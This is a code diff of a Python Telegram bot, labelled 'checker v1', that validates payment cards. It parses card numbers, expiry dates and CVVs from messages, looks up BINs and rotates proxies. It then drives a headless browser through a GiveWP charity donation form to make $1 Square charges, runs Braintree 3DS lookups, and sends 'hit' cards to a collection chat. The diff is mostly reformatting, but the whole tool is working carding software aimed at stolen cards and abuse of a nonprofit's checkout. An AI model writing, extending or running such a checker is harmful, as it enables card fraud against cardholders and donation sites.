@@ -1,13 +1,11 @@
 #!/usr/bin/env python3
 # ============================================================
 #  main.py — GiveWP Square + Braintree 3DS
-#  v5 Final — ENTITY_TEXT_INVALID fixed, tools/auth fixed,
-#             colored buttons restored (Stripe Auth removed)
+#  v5 Final — Colored buttons + custom emoji IDs + unfreeze fix
 # ============================================================
 
 import os
 import re
-import sys
 import json
 import time
 import base64
@@ -100,173 +98,7 @@ _sq_dead_proxies = set()
 
 bot = AsyncTeleBot(TOKEN, parse_mode="HTML")
 
-# ==================== Keyboard helpers ====================
-def make_btn(text, data, style=None, icon=None):
-    """Create InlineKeyboardButton with optional style/icon via add_extra."""
-    btn = types.InlineKeyboardButton(text=text, callback_data=data)
-    extra = {}
-    if style:
-        extra["style"] = style
-    if icon:
-        extra["icon_custom_emoji_id"] = icon
-    if extra:
-        try:
-            btn = btn.add_extra(**extra)
-        except Exception:
-            pass
-    return btn
-
-def kb(rows):
-    markup = types.InlineKeyboardMarkup()
-    for row in rows:
-        btn_row = []
-        for b in row:
-            if isinstance(b, dict):
-                btn_row.append(make_btn(
-                    b["text"], b["callback_data"],
-                    style=b.get("style"), icon=b.get("icon_custom_emoji_id")
-                ))
-            else:
-                btn_row.append(b)
-        markup.row(*btn_row)
-    return markup
-
-async def safe_edit(call, text, rows=None):
-    markup = kb(rows) if rows is not None else None
-    try:
-        await bot.edit_message_caption(caption=text, chat_id=call.message.chat.id,
-                                       message_id=call.message.message_id, reply_markup=markup)
-    except Exception:
-        try:
-            await bot.edit_message_text(text, call.message.chat.id,
-                                        call.message.message_id, reply_markup=markup)
-        except Exception:
-            pass
-
-# ==================== Telethon ====================
-tg_client = None
-tg_lock = asyncio.Lock()
-
-def _load_session():
-    if os.path.exists(TG_SESSION_FILE):
-        try:
-            with open(TG_SESSION_FILE, "r") as f:
-                return f.read().strip()
-        except Exception:
-            return None
-    return None
-
-async def init_telethon():
-    global tg_client
-    if not TG_API_ID or not TG_API_HASH: return False
-    s = _load_session()
-    if not s: return False
-    try:
-        try: StringSession(s)
-        except Exception: return False
-        tg_client = TelegramClient(StringSession(s), TG_API_ID, TG_API_HASH)
-        await tg_client.connect()
-        if not await tg_client.is_user_authorized():
-            await tg_client.disconnect()
-            tg_client = None
-            return False
-        return True
-    except Exception:
-        tg_client = None
-        return False
-
-async def reload_telethon(new_session):
-    global tg_client
-    async with tg_lock:
-        if tg_client:
-            try: await tg_client.disconnect()
-            except Exception: pass
-            tg_client = None
-        with open(TG_SESSION_FILE, "w") as f:
-            f.write(new_session)
-        return await init_telethon()
-
-# ==================== Card Regex ====================
-CARD_REGEX = re.compile(
-    r'(?<!\d)(\d{12,19})\s*[|:/\s]\s*(\d{1,2})\s*[|:/\s]\s*(\d{2,4})\s*[|:/\s]\s*(\d{3,4})(?!\d)'
-)
-
-def normalize_card(card):
-    parts = card.split("|")
-    if len(parts) < 4: return None
-    try:
-        num, mm, yy, cvv = parts[0].strip(), parts[1].strip(), parts[2].strip(), parts[3].strip()
-        if len(num) < 12 or len(num) > 19 or not num.isdigit(): return None
-        m = int(mm)
-        if m < 1 or m > 12: return None
-        if len(yy) == 2: yy = "20" + yy
-        if len(yy) != 4: return None
-        y = int(yy)
-        if y < 2000 or y > 2099: return None
-        if len(cvv) < 3 or len(cvv) > 4 or not cvv.isdigit(): return None
-        return f"{num}|{m:02d}|{yy}|{cvv}"
-    except Exception:
-        return None
-
-def is_expired(card):
-    try:
-        p = card.split("|")
-        m = int(p[1]); y = int(p[2])
-        now = datetime.now()
-        return y < now.year or (y == now.year and m < now.month)
-    except Exception:
-        return True
-
-def extract_cards_from_text(text):
-    out = []
-    for m in CARD_REGEX.finditer(text):
-        n, mm, yy, cvv = m.groups()
-        c = normalize_card(f"{n}|{mm}|{yy}|{cvv}")
-        if c: out.append(c)
-    return out
-
-# ==================== BIN ====================
-async def get_bin_info(bin_number):
-    if bin_number in BIN_CACHE: return BIN_CACHE[bin_number]
-    for url in [f"https://bins.antipublic.cc/bins/{bin_number}", f"https://lookup.binlist.net/{bin_number}"]:
-        try:
-            async with httpx.AsyncClient(timeout=10) as client:
-                r = await client.get(url)
-            if r.status_code != 200: continue
-            data = r.json()
-            brand = data.get("scheme") or data.get("brand") or data.get("type")
-            card_type = data.get("type") or data.get("card_type")
-            bank = data.get("bank", {}).get("name") if isinstance(data.get("bank"), dict) else data.get("bank")
-            country = data.get("country", {}).get("name") if isinstance(data.get("country"), dict) else data.get("country")
-            if not bank: bank = data.get("issuer") or data.get("bank_name")
-            if not country: country = data.get("country_name")
-            if brand or bank or country:
-                result = (f"{brand or 'Unknown'} - {card_type or 'Unknown'}", bank or "Unknown", country or "Unknown")
-                BIN_CACHE[bin_number] = result
-                return result
-        except Exception:
-            continue
-        await asyncio.sleep(0.3)
-    return "Unknown", "Unknown", "Unknown"
-
-async def get_country_code(bin_number):
-    if bin_number in BIN_CACHE:
-        return BIN_CACHE[bin_number][2]
-    for url in [f"https://bins.antipublic.cc/bins/{bin_number}", f"https://lookup.binlist.net/{bin_number}"]:
-        try:
-            async with httpx.AsyncClient(timeout=10) as client:
-                r = await client.get(url)
-            if r.status_code != 200: continue
-            data = r.json()
-            country = data.get("country", {}).get("name") if isinstance(data.get("country"), dict) else data.get("country")
-            if not country: country = data.get("country_name")
-            if country: return country
-        except Exception:
-            continue
-        await asyncio.sleep(0.3)
-    return "Unknown"
-
-# ==================== Premium Emoji (FIXED) ====================
+# ==================== Premium Emoji ====================
 PREMIUM_EMOJI_IDS = {
     "⚡": "6037229996622225123", "📌": "6037597564218384009", "🤖": "6039619012051082706",
     "🔥": "5206607081334906820", "💳": "5445353829304387411", "💵": "5197434882321567830",
@@ -282,15 +114,250 @@ PREMIUM_EMOJI_IDS = {
     "📤": "6026056450223116307", "📥": "6026056450223116307", "😱": "5222466772061436244",
     "🎁": "6026316531967726726", "⏸": "6026056450223116307", "💸": "5231449120635370684",
     "🛍": "5229064374403998351", "🔜": "5440621591387980068", "⏹": "5359543311897998264",
-    "ADMIN": "6125216237086579378", "GATE": "5929335569128623821", "BOT": "6039619012051082706",
-    "VIP": "6039601162167000043", "TOOLS": "6026056450223116307",
+    "ADMIN": "5769407874836995779", "GATE": "6042051651462766312", "BOT": "6039619012051082706",
+    "VIP": "6039601162167000043", "TOOLS": "5766923897681225955",
     "⛔": "6041670868252237690", "⏺": "6026056450223116307", "😬": "6125216237086579378",
     "💸️": "6122682287986317242", "📋": "5978964719392787593",
-    "🧪": "5967643103996158855", "⚠️": "5420323339723881652"
+    "🧪": "5967643103996158855", "⚠️": "5420323339723881652",
 }
 
+# ==================== Keyboard & Callback Unfreeze Helpers ====================
+async def ack_call(call, text=None, show_alert=False):
+    try:
+        await asyncio.wait_for(
+            bot.answer_callback_query(call.id, text=text, show_alert=show_alert),
+            timeout=3,
+        )
+    except Exception:
+        pass
+
+
+def make_btn(text, data, style=None, icon=None):
+    btn = types.InlineKeyboardButton(text=text, callback_data=data)
+    extra = {}
+    if style:
+        extra["style"] = style
+    if icon:
+        extra["icon_custom_emoji_id"] = icon
+    if extra:
+        try:
+            btn = btn.add_extra(**extra)
+        except Exception:
+            pass
+    return btn
+
+
+def kb(rows):
+    markup = types.InlineKeyboardMarkup()
+    for row in rows:
+        btn_row = []
+        for b in row:
+            if isinstance(b, dict):
+                btn_row.append(make_btn(
+                    b["text"],
+                    b["callback_data"],
+                    style=b.get("style"),
+                    icon=b.get("icon_custom_emoji_id"),
+                ))
+            else:
+                btn_row.append(b)
+        markup.row(*btn_row)
+    return markup
+
+
+async def safe_edit(call, text, rows=None):
+    markup = kb(rows) if rows is not None else None
+    try:
+        await asyncio.wait_for(
+            bot.edit_message_caption(
+                caption=text,
+                chat_id=call.message.chat.id,
+                message_id=call.message.message_id,
+                reply_markup=markup,
+            ),
+            timeout=6,
+        )
+        return
+    except Exception:
+        pass
+
+    try:
+        await asyncio.wait_for(
+            bot.edit_message_text(
+                text,
+                call.message.chat.id,
+                call.message.message_id,
+                reply_markup=markup,
+            ),
+            timeout=6,
+        )
+        return
+    except Exception as e:
+        if "message is not modified" in str(e).lower():
+            return
+
+    try:
+        await asyncio.wait_for(
+            bot.send_message(call.message.chat.id, text, reply_markup=markup),
+            timeout=6,
+        )
+    except Exception:
+        pass
+
+
+# ==================== Telethon ====================
+tg_client = None
+tg_lock = asyncio.Lock()
+
+
+def _load_session():
+    if os.path.exists(TG_SESSION_FILE):
+        try:
+            with open(TG_SESSION_FILE, "r") as f:
+                return f.read().strip()
+        except Exception:
+            return None
+    return None
+
+
+async def init_telethon():
+    global tg_client
+    if not TG_API_ID or not TG_API_HASH:
+        return False
+    s = _load_session()
+    if not s:
+        return False
+    try:
+        StringSession(s)
+        tg_client = TelegramClient(StringSession(s), TG_API_ID, TG_API_HASH)
+        await tg_client.connect()
+        if not await tg_client.is_user_authorized():
+            await tg_client.disconnect()
+            tg_client = None
+            return False
+        return True
+    except Exception:
+        tg_client = None
+        return False
+
+
+async def reload_telethon(new_session):
+    global tg_client
+    async with tg_lock:
+        if tg_client:
+            try:
+                await tg_client.disconnect()
+            except Exception:
+                pass
+            tg_client = None
+        with open(TG_SESSION_FILE, "w") as f:
+            f.write(new_session)
+        return await init_telethon()
+
+
+# ==================== Card Regex ====================
+CARD_REGEX = re.compile(
+    r'(?<!\d)(\d{12,19})\s*[|:/\s]\s*(\d{1,2})\s*[|:/\s]\s*(\d{2,4})\s*[|:/\s]\s*(\d{3,4})(?!\d)'
+)
+
+
+def normalize_card(card):
+    parts = card.split("|")
+    if len(parts) < 4:
+        return None
+    try:
+        num, mm, yy, cvv = parts[0].strip(), parts[1].strip(), parts[2].strip(), parts[3].strip()
+        if len(num) < 12 or len(num) > 19 or not num.isdigit():
+            return None
+        m = int(mm)
+        if m < 1 or m > 12:
+            return None
+        if len(yy) == 2:
+            yy = "20" + yy
+        if len(yy) != 4:
+            return None
+        y = int(yy)
+        if y < 2000 or y > 2099:
+            return None
+        if len(cvv) < 3 or len(cvv) > 4 or not cvv.isdigit():
+            return None
+        return f"{num}|{m:02d}|{yy}|{cvv}"
+    except Exception:
+        return None
+
+
+def is_expired(card):
+    try:
+        p = card.split("|")
+        m = int(p[1])
+        y = int(p[2])
+        now = datetime.now()
+        return y < now.year or (y == now.year and m < now.month)
+    except Exception:
+        return True
+
+
+def extract_cards_from_text(text):
+    out = []
+    for m in CARD_REGEX.finditer(text):
+        n, mm, yy, cvv = m.groups()
+        c = normalize_card(f"{n}|{mm}|{yy}|{cvv}")
+        if c:
+            out.append(c)
+    return out
+
+
+# ==================== BIN ====================
+async def get_bin_info(bin_number):
+    if bin_number in BIN_CACHE:
+        return BIN_CACHE[bin_number]
+    for url in [f"https://bins.antipublic.cc/bins/{bin_number}", f"https://lookup.binlist.net/{bin_number}"]:
+        try:
+            async with httpx.AsyncClient(timeout=10) as client:
+                r = await client.get(url)
+            if r.status_code != 200:
+                continue
+            data = r.json()
+            brand = data.get("scheme") or data.get("brand") or data.get("type")
+            card_type = data.get("type") or data.get("card_type")
+            bank = data.get("bank", {}).get("name") if isinstance(data.get("bank"), dict) else data.get("bank")
+            country = data.get("country", {}).get("name") if isinstance(data.get("country"), dict) else data.get("country")
+            if not bank:
+                bank = data.get("issuer") or data.get("bank_name")
+            if not country:
+                country = data.get("country_name")
+            if brand or bank or country:
+                result = (f"{brand or 'Unknown'} - {card_type or 'Unknown'}", bank or "Unknown", country or "Unknown")
+                BIN_CACHE[bin_number] = result
+                return result
+        except Exception:
+            continue
+        await asyncio.sleep(0.3)
+    return "Unknown", "Unknown", "Unknown"
+
+
+async def get_country_code(bin_number):
+    if bin_number in BIN_CACHE:
+        return BIN_CACHE[bin_number][2]
+    for url in [f"https://bins.antipublic.cc/bins/{bin_number}", f"https://lookup.binlist.net/{bin_number}"]:
+        try:
+            async with httpx.AsyncClient(timeout=10) as client:
+                r = await client.get(url)
+            if r.status_code != 200:
+                continue
+            data = r.json()
+            country = data.get("country", {}).get("name") if isinstance(data.get("country"), dict) else data.get("country")
+            if not country:
+                country = data.get("country_name")
+            if country:
+                return country
+        except Exception:
+            continue
+        await asyncio.sleep(0.3)
+    return "Unknown"
+
+
 def premium_emoji(text):
-    """Preserve <code>...</code> blocks — don't inject tg-emoji inside them."""
     if not text:
         return text
     parts = re.split(r'(<code>.*?</code>)', text, flags=re.DOTALL)
@@ -305,33 +372,59 @@ def premium_emoji(text):
             out.append(p)
     return ''.join(out)
 
+
 def get_user_status(user_id):
-    if user_id in ADMINS: return "Admin 👑"
-    if user_id in VIP_USERS and VIP_USERS[user_id] > time.time(): return "Premium 💎"
+    if user_id in ADMINS:
+        return "Admin 👑"
+    if user_id in VIP_USERS and VIP_USERS[user_id] > time.time():
+        return "Premium 💎"
     return "Free User 🤖"
 
+
 def get_scr_limit(user_id):
-    if user_id in ADMINS: return SCR_LIMITS["admin"]
-    if user_id in VIP_USERS and VIP_USERS[user_id] > time.time(): return SCR_LIMITS["vip"]
+    if user_id in ADMINS:
+        return SCR_LIMITS["admin"]
+    if user_id in VIP_USERS and VIP_USERS[user_id] > time.time():
+        return SCR_LIMITS["vip"]
     return SCR_LIMITS["free"]
+
 
 # ==================== Ban ====================
 BLOCK_FILE = "blockusers.txt"
+
+
 def load_blocked():
     if not os.path.exists(BLOCK_FILE):
-        open(BLOCK_FILE, "w").close(); return set()
+        open(BLOCK_FILE, "w").close()
+        return set()
     with open(BLOCK_FILE, "r") as f:
         return set(l.strip() for l in f if l.strip())
+
+
 def save_blocked(s):
     with open(BLOCK_FILE, "w") as f:
-        for uid in s: f.write(f"{uid}\n")
-def is_banned(uid): return str(uid) in load_blocked()
+        for uid in s:
+            f.write(f"{uid}\n")
+
+
+def is_banned(uid):
+    return str(uid) in load_blocked()
+
+
 def add_ban(uid):
-    s = load_blocked(); s.add(str(uid)); save_blocked(s)
+    s = load_blocked()
+    s.add(str(uid))
+    save_blocked(s)
+
+
 def remove_ban(uid):
-    s = load_blocked(); s.discard(str(uid)); save_blocked(s)
+    s = load_blocked()
+    s.discard(str(uid))
+    save_blocked(s)
+
 
 BAN_REPLY_TEXT = "You have been banned. Please contact the admin to get unbanned."
+
 
 def banned_guard(message):
     if is_banned(message.from_user.id):
@@ -342,29 +435,17 @@ def banned_guard(message):
         return True
     return False
 
-# ==================== Braintree ====================
-def bt_lookup_bin(bin_num):
-    try:
-        r = httpx.get(
-            f"https://lookup.binlist.net/{bin_num}",
-            headers={'Accept-Version': '3', 'User-Agent': 'Mozilla/5.0'},
-            timeout=5
-        )
-        data = r.json()
-        scheme = data.get('scheme', 'UNKNOWN').upper()
-        card_type = data.get('type', 'UNKNOWN').upper()
-        bank = data.get('bank', {}).get('name', 'GENERIC').upper()
-        country_code = data.get('country', {}).get('alpha2', 'XX').upper()
-        prepaid = data.get('prepaid', False)
-        return f"{scheme} {card_type} - {bank} ({country_code})" + (" | PREPAID" if prepaid else "")
-    except Exception:
-        return "UNKNOWN BIN"
 
+# ==================== Braintree ====================
 def bt_detect_brand(cc):
-    if cc.startswith("4"): return "VISA"
-    if cc.startswith("5"): return "MASTERCARD"
-    if cc.startswith("3"): return "AMEX"
+    if cc.startswith("4"):
+        return "VISA"
+    if cc.startswith("5"):
+        return "MASTERCARD"
+    if cc.startswith("3"):
+        return "AMEX"
     return "DISCOVER"
+
 
 class BraintreeChecker:
     def __init__(self):
@@ -402,7 +483,8 @@ class BraintreeChecker:
         return False
 
     def tokenize_card(self, cc, mm, yy, cvv):
-        if len(yy) == 2: yy = "20" + yy
+        if len(yy) == 2:
+            yy = "20" + yy
         query = """mutation TokenizeCreditCard($input: TokenizeCreditCardInput!) {
             tokenizeCreditCard(input: $input) { token creditCard { bin brandCode last4 } }
         }"""
@@ -459,11 +541,13 @@ class BraintreeChecker:
         return {}
 
     def parse_status(self, lookup):
-        try: return lookup["paymentMethod"]["threeDSecureInfo"]["status"]
+        try:
+            return lookup["paymentMethod"]["threeDSecureInfo"]["status"]
         except Exception:
             ls = json.dumps(lookup)
             for code in STATUS_MAP:
-                if code in ls: return code
+                if code in ls:
+                    return code
         return "no_response"
 
     def get_enrolled(self, lookup, result_code):
@@ -486,7 +570,8 @@ class BraintreeChecker:
                     'last4': '0000', 'enrolled': 'N/A', 'time': 0}
         cc, mm, yy, cvv = parts[0].strip(), parts[1].strip().zfill(2), parts[2].strip(), parts[3].strip()
         t0 = time.time()
-        if not self.auth or not self.merch: self.refresh(force=True)
+        if not self.auth or not self.merch:
+            self.refresh(force=True)
         token, last4, brand, err = self.tokenize_card(cc, mm, yy, cvv)
         if not token and self.refresh(force=True):
             token, last4, brand, err = self.tokenize_card(cc, mm, yy, cvv)
@@ -500,7 +585,9 @@ class BraintreeChecker:
                 'brand': brand, 'last4': last4, 'enrolled': self.get_enrolled(lookup, rc),
                 'time': time.time() - t0}
 
+
 bt_checker = BraintreeChecker()
+
 
 # ==================== Square (GiveWP) ====================
 def _load_square_url():
@@ -513,15 +600,18 @@ def _load_square_url():
             return SQUARE_DEFAULT_URL
     return SQUARE_DEFAULT_URL
 
+
 def _save_square_url(url):
     with open(SQUARE_URL_FILE, "w") as f:
         f.write(url)
+
 
 def _sq_parse_proxy(s):
     p = s.split(":")
     if len(p) == 4:
         return {"host": p[0], "port": p[1], "user": p[2], "pass": p[3]}
     return None
+
 
 def _sq_get_next_proxy():
     global _sq_proxy_cycle
@@ -536,9 +626,11 @@ def _sq_get_next_proxy():
             continue
         return _sq_parse_proxy(proxy_str)
 
+
 def _sq_mark_proxy_dead(proxy_str):
     if proxy_str:
         _sq_dead_proxies.add(proxy_str)
+
 
 class GiveWPSquareChecker:
     def __init__(self, target_url, timeout=180, headless=True, debug=False, proxy=None):
@@ -549,9 +641,6 @@ class GiveWPSquareChecker:
         self.proxy = proxy
         self.ua = ("Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 "
                    "(KHTML, like Gecko) Chrome/137.0.0.0 Safari/537.36")
-
-    def _log(self, msg):
-        if self.debug: print(f"[SQ] {msg}", flush=True)
 
     async def _submit_async(self, card_number, exp_month, exp_year, cvv,
                              email="wafabro657@gmail.com", first_name="Brop", last_name="Wafa",
@@ -610,14 +699,17 @@ class GiveWPSquareChecker:
                             post = req.post_data
                             if post:
                                 m = re.search(r'"(cnon:[^"]+)"', post)
-                                if m: captured["nonce"] = m.group(1)
-                        except Exception: pass
+                                if m:
+                                    captured["nonce"] = m.group(1)
+                        except Exception:
+                            pass
 
                 async def on_response(resp):
                     try:
                         if "givewp-route=donate" in resp.url:
                             response_data["checkout_response"] = await resp.text()
-                    except Exception: pass
+                    except Exception:
+                        pass
 
                 async def intercept_donate(route):
                     request = route.request
@@ -649,13 +741,16 @@ class GiveWPSquareChecker:
                     for f in page.frames:
                         fu = f.url or ""
                         if "givewp-route=donation-form-view" in fu and "form-id=1720" in fu:
-                            give_frame = f; break
-                    if give_frame: break
+                            give_frame = f
+                            break
+                    if give_frame:
+                        break
                     await page.wait_for_timeout(500)
                 if not give_frame:
                     for f in page.frames:
                         if "givewp-route=donation-form-view" in (f.url or ""):
-                            give_frame = f; break
+                            give_frame = f
+                            break
                 if not give_frame:
                     return {"ok": False, "status": "ERROR", "message": "GiveWP iframe not found"}
 
@@ -666,8 +761,11 @@ class GiveWPSquareChecker:
                     try:
                         loc = give_frame.locator(sel).first
                         if await loc.count() > 0:
-                            await loc.click(timeout=5000); one_time_clicked = True; break
-                    except Exception: continue
+                            await loc.click(timeout=5000)
+                            one_time_clicked = True
+                            break
+                    except Exception:
+                        continue
                 if not one_time_clicked:
                     try:
                         await give_frame.evaluate("""() => {
@@ -678,7 +776,8 @@ class GiveWPSquareChecker:
                             }
                             return false;
                         }""")
-                    except Exception: pass
+                    except Exception:
+                        pass
                 await give_frame.wait_for_timeout(1500)
 
                 for sel in ['input#amount-custom', 'input[placeholder*="amount" i]']:
@@ -686,11 +785,15 @@ class GiveWPSquareChecker:
                         loc = give_frame.locator(sel).first
                         if await loc.count() > 0:
                             await loc.scroll_into_view_if_needed()
-                            await loc.click(); await give_frame.wait_for_timeout(200)
-                            await loc.fill(""); await give_frame.wait_for_timeout(200)
+                            await loc.click()
+                            await give_frame.wait_for_timeout(200)
+                            await loc.fill("")
+                            await give_frame.wait_for_timeout(200)
                             await loc.type(amount, delay=50)
-                            await give_frame.wait_for_timeout(500); break
-                    except Exception: continue
+                            await give_frame.wait_for_timeout(500)
+                            break
+                    except Exception:
+                        continue
                 await give_frame.wait_for_timeout(1500)
 
                 for sel in ['button[type="submit"]:has-text("Donate now")',
@@ -698,10 +801,12 @@ class GiveWPSquareChecker:
                     try:
                         btn = give_frame.locator(sel).first
                         if await btn.count() > 0 and await btn.is_enabled():
-                            await btn.click(timeout=10000); break
-                    except Exception: continue
+                            await btn.click(timeout=10000)
+                            break
+                    except Exception:
+                        continue
 
-                for i in range(18):
+                for _ in range(18):
                     await give_frame.wait_for_timeout(1000)
                     try:
                         v = await give_frame.evaluate("""() => {
@@ -713,8 +818,10 @@ class GiveWPSquareChecker:
                             }
                             return false;
                         }""")
-                        if v: break
-                    except Exception: pass
+                        if v:
+                            break
+                    except Exception:
+                        pass
 
                 for sel, val in [('input[name="firstName"]', first_name),
                                  ('input[name="lastName"]', last_name),
@@ -722,20 +829,25 @@ class GiveWPSquareChecker:
                     try:
                         loc = give_frame.locator(sel).first
                         if await loc.count() > 0:
-                            await loc.click(); await give_frame.wait_for_timeout(100)
-                            await loc.fill(""); await give_frame.wait_for_timeout(100)
+                            await loc.click()
+                            await give_frame.wait_for_timeout(100)
+                            await loc.fill("")
+                            await give_frame.wait_for_timeout(100)
                             await loc.type(val, delay=30)
-                    except Exception: pass
+                    except Exception:
+                        continue
                 await give_frame.wait_for_timeout(1500)
                 for sel in ['button[type="submit"]:has-text("Continue")',
                             'button:has-text("Continue")', 'button[type="submit"]']:
                     try:
                         btn = give_frame.locator(sel).first
                         if await btn.count() > 0 and await btn.is_enabled():
-                            await btn.click(timeout=10000); break
-                    except Exception: continue
+                            await btn.click(timeout=10000)
+                            break
+                    except Exception:
+                        continue
 
-                for i in range(18):
+                for _ in range(18):
                     await give_frame.wait_for_timeout(1000)
                     try:
                         v = await give_frame.evaluate("""() => {
@@ -747,12 +859,16 @@ class GiveWPSquareChecker:
                             }
                             return false;
                         }""")
-                        if v: break
-                    except Exception: pass
+                        if v:
+                            break
+                    except Exception:
+                        pass
                 await give_frame.wait_for_timeout(2000)
 
-                try: await give_frame.select_option('select[name="country"]', "US", timeout=5000)
-                except Exception: pass
+                try:
+                    await give_frame.select_option('select[name="country"]', "US", timeout=5000)
+                except Exception:
+                    pass
                 await give_frame.wait_for_timeout(2000)
                 for sel, val in [('input[name="address1"]', address1),
                                  ('input[name="address2"]', address2),
@@ -761,27 +877,36 @@ class GiveWPSquareChecker:
                     try:
                         loc = give_frame.locator(sel).first
                         if await loc.count() > 0:
-                            await loc.click(); await give_frame.wait_for_timeout(100)
-                            await loc.fill(""); await give_frame.wait_for_timeout(100)
+                            await loc.click()
+                            await give_frame.wait_for_timeout(100)
+                            await loc.fill("")
+                            await give_frame.wait_for_timeout(100)
                             await loc.type(val, delay=30)
-                    except Exception: pass
+                    except Exception:
+                        continue
                 for sel in ['select[name="state"]', 'select[autocomplete="address-level1"]']:
                     try:
                         s = give_frame.locator(sel).first
                         if await s.count() > 0:
-                            await s.select_option(state, timeout=5000); break
-                    except Exception: continue
+                            await s.select_option(state, timeout=5000)
+                            break
+                    except Exception:
+                        continue
                 await give_frame.wait_for_timeout(1000)
-                try: await give_frame.check('input#square', timeout=5000)
-                except Exception: pass
+                try:
+                    await give_frame.check('input#square', timeout=5000)
+                except Exception:
+                    pass
                 await give_frame.wait_for_timeout(3000)
 
                 card_frame = None
                 for _ in range(40):
                     for f in give_frame.child_frames:
                         if "single-card-" in (f.name or "") or "single-card-element" in (f.url or ""):
-                            card_frame = f; break
-                    if card_frame: break
+                            card_frame = f
+                            break
+                    if card_frame:
+                        break
                     await give_frame.wait_for_timeout(500)
                 if not card_frame:
                     return {"ok": False, "status": "ERROR", "message": "card iframe not found"}
@@ -791,7 +916,8 @@ class GiveWPSquareChecker:
                         try:
                             loc = card_frame.locator(sel).first
                             if await loc.count() > 0:
-                                await loc.click(); await card_frame.wait_for_timeout(300)
+                                await loc.click()
+                                await card_frame.wait_for_timeout(300)
                                 await page.keyboard.press("Control+A")
                                 await page.keyboard.press("Delete")
                                 await card_frame.wait_for_timeout(200)
@@ -800,7 +926,8 @@ class GiveWPSquareChecker:
                                 await page.keyboard.press("Tab")
                                 await card_frame.wait_for_timeout(800)
                                 return True
-                        except Exception: continue
+                        except Exception:
+                            continue
                     return False
 
                 await type_card(['#cardNumber', 'input[name="cardNumber"]'], card_number)
@@ -814,15 +941,19 @@ class GiveWPSquareChecker:
                     try:
                         loc = card_frame.locator(sel).first
                         if await loc.count() > 0 and await loc.is_visible():
-                            await loc.click(); await card_frame.wait_for_timeout(300)
+                            await loc.click()
+                            await card_frame.wait_for_timeout(300)
                             await page.keyboard.type(zip_code, delay=100)
                             await card_frame.wait_for_timeout(300)
-                            await page.keyboard.press("Tab"); break
-                    except Exception: continue
+                            await page.keyboard.press("Tab")
+                            break
+                    except Exception:
+                        continue
 
-                for i in range(20):
+                for _ in range(20):
                     await give_frame.wait_for_timeout(1000)
-                    if captured["nonce"]: break
+                    if captured["nonce"]:
+                        break
                     try:
                         val = await give_frame.evaluate("""() => {
                             const inputs = document.querySelectorAll('input');
@@ -831,8 +962,11 @@ class GiveWPSquareChecker:
                             }
                             return null;
                         }""")
-                        if val: captured["nonce"] = val; break
-                    except Exception: pass
+                        if val:
+                            captured["nonce"] = val
+                            break
+                    except Exception:
+                        pass
                 await give_frame.wait_for_timeout(1000)
 
                 submitted = False
@@ -841,14 +975,18 @@ class GiveWPSquareChecker:
                     try:
                         btn = give_frame.locator(sel).first
                         if await btn.count() > 0 and await btn.is_enabled():
-                            await btn.click(timeout=10000); submitted = True; break
-                    except Exception: continue
+                            await btn.click(timeout=10000)
+                            submitted = True
+                            break
+                    except Exception:
+                        continue
                 if not submitted:
                     return {"ok": False, "status": "ERROR", "message": "submit button not found"}
 
-                for i in range(60):
+                for _ in range(60):
                     await page.wait_for_timeout(1000)
-                    if response_data["checkout_response"]: break
+                    if response_data["checkout_response"]:
+                        break
 
                 if response_data["checkout_response"]:
                     try:
@@ -864,7 +1002,6 @@ class GiveWPSquareChecker:
                             return {"ok": False, "status": "DECLINED",
                                     "message": f"redirect (not receipt): {rurl[:100]}",
                                     "nonce": captured["nonce"]}
-                        success = j.get("success", False)
                         data = j.get("data", {})
                         errs = data.get("errors", {})
                         err_inner = errs.get("errors", {})
@@ -912,13 +1049,15 @@ class GiveWPSquareChecker:
         result["elapsed"] = round(time.time() - t0, 2)
         return result
 
+
 square_semaphore = asyncio.Semaphore(2)
+
 
 async def check_square_card(card_full):
     async with square_semaphore:
         url = _load_square_url()
         last_result = None
-        for attempt in range(3):
+        for _ in range(3):
             proxy = _sq_get_next_proxy()
             try:
                 gw = GiveWPSquareChecker(url, debug=False, headless=True, proxy=proxy)
@@ -940,6 +1079,7 @@ async def check_square_card(card_full):
         return last_result or {"ok": False, "status": "ERROR", "message": "all attempts failed",
                                "card": card_full, "elapsed": 0}
 
+
 # ==================== Hit Sender ====================
 async def send_hit(chat_id, hc, username, status_text, response, gateway_name):
     txt = f"""⚡ 𝗵𝗶𝘁 𝗗𝗲𝘁𝗲𝗰𝘁𝗲𝗱 #{hc} 📌
@@ -950,8 +1090,11 @@ async def send_hit(chat_id, hc, username, status_text, response, gateway_name):
 ⚡ 𝐆𝐚𝐭𝐞𝐰𝐚𝐲: {gateway_name}
 - - - - - - - - - - - - - - - - - - - - - -
 🤖 checker v1"""
-    try: await bot.send_message(HIT_CHAT_ID, premium_emoji(txt))
-    except Exception: pass
+    try:
+        await bot.send_message(HIT_CHAT_ID, premium_emoji(txt))
+    except Exception:
+        pass
+
 
 # ==================== Formatters ====================
 async def format_braintree_response(card_full, result_dict, taken, username, user_status, mode="Single"):
@@ -965,9 +1108,12 @@ async def format_braintree_response(card_full, result_dict, taken, username, use
                'authenticate_frictionless_failed': ('Failed', '⚠️'),
                'authenticate_rejected': ('Not Enrolled', '⚠️'),
                'lookup_card_error': ('Not Enrolled', '⚠️')}
-    if message in mapping: ds, se = mapping[message]
-    elif status == 'ERROR': ds, se = 'Error', '❌'
-    else: ds, se = message or 'Unknown', '❓'
+    if message in mapping:
+        ds, se = mapping[message]
+    elif status == 'ERROR':
+        ds, se = 'Error', '❌'
+    else:
+        ds, se = message or 'Unknown', '❓'
     return premium_emoji(f"""💳 #brantree_3ds [{mode}]
 - - - - - - - - - - - - - - - - - - - - - -
 📋 𝗖𝗖 : <code>{card_full}</code>
@@ -982,15 +1128,20 @@ async def format_braintree_response(card_full, result_dict, taken, username, use
 - - - - - - - - - - - - - - - - - - - - - -
 🤖 checker v1""")
 
+
 async def format_square_response(card_full, result, taken, username, user_status, mode="Single"):
     bin_number = card_full.split("|")[0][:6]
     info, bank, country = await get_bin_info(bin_number)
     status = result.get("status", "ERROR")
     message = result.get("message", "")
-    if status == "CHARGE": se, st = "🔥", "Charge $1"
-    elif status == "LIVE": se, st = "💵", "Live (Insufficient)"
-    elif status == "DECLINED": se, st = "❌", "Declined"
-    else: se, st = "⚠️", "Error"
+    if status == "CHARGE":
+        se, st = "🔥", "Charge $1"
+    elif status == "LIVE":
+        se, st = "💵", "Live (Insufficient)"
+    elif status == "DECLINED":
+        se, st = "❌", "Declined"
+    else:
+        se, st = "⚠️", "Error"
     return premium_emoji(f"""💳 #Square_1$ [{mode}]
 - - - - - - - - - - - - - - - - - - - - - -
